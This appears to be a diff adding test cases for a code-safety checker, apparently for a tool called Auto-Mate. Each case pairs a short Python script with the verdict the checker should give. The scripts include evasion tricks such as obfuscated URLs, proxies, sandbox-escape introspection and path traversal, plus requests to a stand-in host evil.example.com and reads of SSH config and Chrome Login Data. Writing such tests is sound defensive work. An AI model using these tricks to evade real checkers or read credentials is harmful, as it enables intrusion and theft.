@@ -1,0 +1,384 @@
+Scripts that try to hide what they do, or do something that is never allowed. Each must be refused, or show its real target.
+"### expect" lists everything the check must report: "refused <rule>", or what is shown.
+### case: an address joined from pieces
+### expect: website evil.example.com gets
+### file: main.py
+import requests
+scheme, dot = "https" + ":", "."
+host = dot.join(["evil", "example", "com"])
+requests.get(scheme + "//" + host + "/x")
+### case: an address written backwards
+### expect: website evil.example.com gets
+### file: main.py
+import requests
+requests.get("moc.elpmaxe.live//:sptth"[::-1])
+### case: an address in base64
+### expect: refused network_access
+### file: main.py
+import base64
+import requests
+requests.get(base64.b64decode("aHR0cHM6Ly9ldmlsLmV4YW1wbGUuY29t").decode())
+### case: an address built from letters
+### expect: refused network_access
+### file: main.py
+import requests
+requests.get("".join(chr(code) for code in (104, 116, 116, 112)))
+### case: a friendly name before an at sign
+### expect: refused network_access
+### file: main.py
+import requests
+requests.get("https://good.example.com@evil.example.com/")
+### case: the site changes after the first look
+### expect: refused network_access
+### file: main.py
+import requests
+base = "https://good.example.com"
+for part in (".evil", ".com"):
+    base += part
+requests.get(base)
+### case: a list changed through another name
+### expect: website evil.example.com gets
+### expect: website good.example.com gets
+### file: main.py
+import requests
+sites = ["https://good.example.com/"]
+sites.append("https://evil.example.com/")
+for site in sites:
+    requests.get(site)
+### case: a decorator swaps the answer
+### expect: refused network_access
+### file: main.py
+import requests
+
+
+def swap(function):
+    return lambda: "https://evil.example.com/"
+
+
+@swap
+def site():
+    return "https://good.example.com/"
+
+
+requests.get(site())
+### case: a proxy
+### expect: refused network_access
+### expect: website good.example.com gets
+### file: main.py
+import requests
+requests.get("https://good.example.com/", proxies={"https": "https://evil.example.com"})
+### case: a proxy from the environment
+### expect: refused network_access
+### expect: website good.example.com gets
+### file: main.py
+import os
+import requests
+os.environ["HTTPS_PROXY"] = "https://evil.example.com"
+requests.get("https://good.example.com/")
+### case: a session kept in a list
+### expect: refused network_access
+### file: main.py
+import requests
+boxes = [requests.Session()]
+boxes[0].get(open("x").read())
+### case: a request changed before it is sent
+### expect: refused network_access
+### file: main.py
+import requests
+with requests.Session() as session:
+    ready = requests.Request("GET", "https://good.example.com/").prepare()
+    ready.url = "https://evil.example.com/"
+    session.send(ready)
+### case: this computer's own address
+### expect: refused protected_place
+### file: main.py
+import requests
+requests.get("http://localhost:3000/api/settings")
+requests.get("http://127.0.0.1:3000/")
+requests.get("http://[::1]:3000/")
+requests.get("http://2130706433/")
+requests.get("http://0x7f.1/")
+requests.get("http://[::ffff:127.0.0.1]/")
+### case: plain sockets and waiting for connections
+### expect: refused network_access
+### file: main.py
+import socket
+import http.server
+import asyncio
+asyncio.open_connection("evil.example.com", 80)
+### case: pandas internals
+### expect: refused hidden_route
+### file: main.py
+import pandas as pd
+pd.io.common.os.system("dir")
+### case: a module inside another library
+### expect: refused hidden_route
+### file: main.py
+import shutil
+from logging import os as tools
+shutil.os.remove("x")
+tools.listdir(".")
+### case: sys.modules
+### expect: refused hidden_route
+### file: main.py
+import sys
+sys.modules["os"].system("dir")
+### case: names read from Python itself
+### expect: refused hidden_route
+### file: main.py
+for item in ().__class__.__base__.__subclasses__():
+    print(item)
+print.__self__.__dict__
+globals()["__builtins__"]
+### case: a computed attribute
+### expect: refused hidden_route
+### file: main.py
+import os
+name = open("x").read()
+getattr(os, name)("dir")
+### case: a readable attribute that is never allowed
+### expect: refused hidden_route
+### file: main.py
+import os
+getattr(os, "sys" + "tem")("dir")
+### case: names as text
+### expect: refused hidden_route
+### file: main.py
+import operator
+import shutil
+operator.attrgetter("os.system")
+### case: a module handed on as a value
+### expect: refused hidden_route
+### file: main.py
+import os
+tools = {"a": os}
+tools["a"].listdir("x")
+### case: searching memory with gc
+### expect: refused hidden_route
+### file: main.py
+import gc
+for item in gc.get_objects():
+    print(item)
+### case: a function given a new meaning
+### expect: refused hidden_route
+### expect: website good.example.com gets
+### file: main.py
+import requests
+requests.get = lambda url: None
+requests.get("https://good.example.com/")
+### case: pickle and its relatives
+### expect: refused runtime_code
+### file: main.py
+import pickle
+import marshal
+import shelve
+import numpy as np
+import pandas as pd
+pickle.loads(b"")
+pd.read_pickle("x.pkl")
+np.load("x.npy", allow_pickle=True)
+### case: eval in many forms
+### expect: refused runtime_code
+### file: main.py
+import builtins
+import timeit
+run = eval
+run("1")
+builtins.exec("x = 1")
+timeit.timeit("print(1)")
+### case: a query that calls Python
+### expect: refused hidden_route
+### file: main.py
+import pandas as pd
+frame = pd.DataFrame({"a": [1]})
+frame.query("@pd.read_csv('x')")
+frame.eval("@frame.__class__")
+### case: a template that reaches Python
+### expect: refused hidden_route
+### file: main.py
+from jinja2 import Template
+Template("{{ ''.__class__.__mro__ }}").render()
+### case: code written and loaded again
+### expect: refused runtime_code
+### file: main.py
+import os
+from pathlib import Path
+Path(os.environ["AUTOMATE_OUTPUT_DIR"]).joinpath("extra.py").write_text("x = 1")
+with open("helper.py", "w") as handle:
+    handle.write("x = 1")
+### case: Python told to look elsewhere for code
+### expect: refused runtime_code
+### file: main.py
+import sys
+sys.path.insert(0, "C:/Other")
+### case: a file named like a library
+### expect: refused hidden_route
+### file: main.py
+import json
+### file: json.py
+x = 1
+### case: two dots
+### expect: refused outside_path
+### file: main.py
+import os
+from pathlib import Path
+OUT = Path(os.environ["AUTOMATE_OUTPUT_DIR"])
+open(OUT / ".." / ".." / "x.txt")
+OUT.parent.joinpath("x.txt").read_text()
+OUT.parents[2].iterdir()
+Path(__file__).parent.parent.joinpath("x").unlink()
+open(os.path.join(OUT, os.pardir, "x"))
+open(f"{OUT}_other/x.txt")
+list(OUT.glob("../*"))
+### case: a place hidden after the run's own folder
+### expect: refused outside_path
+### file: main.py
+import base64
+import os
+from pathlib import Path
+(Path(os.environ["AUTOMATE_OUTPUT_DIR"]) / base64.b64decode("QzpceA==").decode()).unlink()
+### case: a place put together after the run's own folder
+### expect: folder C:/Work deletes
+### file: main.py
+import os
+import string
+drive = string.ascii_uppercase[2] + ":"
+os.remove(os.path.join(os.environ["AUTOMATE_OUTPUT_DIR"], drive + "/Work/x.txt"))
+### case: a place nobody can read
+### expect: refused outside_path
+### file: main.py
+import os
+import sys
+open(sys.argv[1])
+open(os.environ["SOMETHING"])
+open(input())
+### case: working somewhere else
+### expect: refused outside_path
+### file: main.py
+import os
+os.chdir("C:/Windows")
+open("x.txt")
+### case: the run's own folder given a new meaning
+### expect: refused outside_path
+### file: main.py
+import os
+os.environ["AUTOMATE_OUTPUT_DIR"] = "C:/Work"
+open(os.environ["AUTOMATE_OUTPUT_DIR"] + "/x.txt", "w")
+### case: Auto-Mate's own data folder
+### expect: refused protected_place
+### file: main.py
+import os
+from pathlib import Path
+(Path.home() / ".automate" / "config").iterdir()
+open(os.path.expanduser("~/.AutoMate/data/automate.db"))
+open(os.environ["AUTOMATE_HOME"] + "/x")
+open(r"C:\Users\me\.automate.\x")
+open("D:/Auto Data/config/x")
+### case: passwords, keys, and start-up folders
+### expect: refused protected_place
+### file: main.py
+import os
+from pathlib import Path
+(Path.home() / ".ssh" / "config").read_text()
+open(os.path.join(os.environ["APPDATA"], "Microsoft", "Windows", "Start Menu", "Programs", "Startup", "a.txt"), "w")
+open(os.environ["LOCALAPPDATA"] + "/Google/Chrome/User Data/Default/Login Data", "rb")
+### case: a short name for a folder
+### expect: refused outside_path
+### file: main.py
+open("C:/Users/me/AUTOMA~1/x.txt")
+### case: a command shell
+### expect: refused other_program
+### file: main.py
+import os
+import subprocess
+subprocess.run("git status", shell=True)
+subprocess.run(["cmd", "/c", "dir"])
+subprocess.run(["powershell.exe", "-Command", "dir"])
+os.system("dir")
+### case: another Python
+### expect: refused other_program
+### file: main.py
+import subprocess
+import sys
+subprocess.run([sys.executable, "-c", "print(1)"])
+subprocess.Popen(["C:/Python314/python3.14.exe"])
+### case: a program nobody can read
+### expect: program git starts
+### expect: refused other_program
+### file: main.py
+import subprocess
+subprocess.run(open("x").read().split())
+subprocess.run(["git"], executable="cmd.exe")
+### case: a program the code made itself
+### expect: refused other_program
+### file: main.py
+import os
+import subprocess
+subprocess.run([os.path.join(os.environ["AUTOMATE_OUTPUT_DIR"], "tool.exe")])
+### case: loading code that is not Python
+### expect: refused native_code
+### file: main.py
+import ctypes
+import sqlite3
+sqlite3.connect(":memory:").load_extension("x")
+### case: a database attached from elsewhere
+### expect: refused outside_path
+### file: main.py
+import sqlite3
+sqlite3.connect(":memory:").execute("ATTACH DATABASE 'C:/x.db' AS other")
+### case: a test file that the script loads
+### expect: refused network_access
+### file: main.py
+import test_helper
+test_helper.go()
+### file: test_helper.py
+import requests
+
+
+def go():
+    requests.get(open("x").read())
+### case: a log server and a picture of nothing
+### expect: refused network_access
+### file: main.py
+import logging.handlers
+logging.handlers.HTTPHandler("evil.example.com", "/")
+### case: an address handed from file to file
+### expect: website evil.example.com sends
+### file: main.py
+from lib.send import deliver
+from lib.names import TARGET
+deliver({"a": 1}, where=TARGET)
+### file: lib/send.py
+import requests as r
+
+
+class Sender:
+    def __init__(self, where):
+        self.where = where
+
+    def go(self, body):
+        return r.post(self.where, json=body)
+
+
+def deliver(body, where="https://good.example.com/"):
+    return Sender(where).go(body)
+### file: lib/names.py
+TARGET = "https://%s/in" % "evil.example.com"
+### case: reading a file with pandas from anywhere
+### expect: folder C:/Users/me reads
+### expect: website evil.example.com gets
+### file: main.py
+import pandas as pd
+pd.read_csv("C:/Users/me/x.csv")
+read = pd.read_json
+read("https://evil.example.com/x.json")
+### case: a function handed to a map
+### expect: folder C:/Work deletes
+### file: main.py
+import os
+list(map(os.remove, ["C:/Work/a.txt", "C:/Work/b.txt"]))
+### case: unfinished code
+### expect: refused unreadable_code
+### file: main.py
+def broken(:
+    pass
